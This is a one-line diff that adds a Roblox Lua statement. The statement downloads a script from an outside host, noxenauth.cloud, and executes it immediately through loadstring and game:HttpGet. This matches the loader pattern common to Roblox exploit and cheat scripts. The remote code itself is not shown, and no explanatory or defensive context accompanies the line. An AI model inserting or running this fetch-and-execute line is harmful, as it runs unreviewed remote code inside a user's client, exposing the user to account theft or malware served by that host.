@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://noxenauth.cloud/raw/nx_dhrosj8h8l"))()
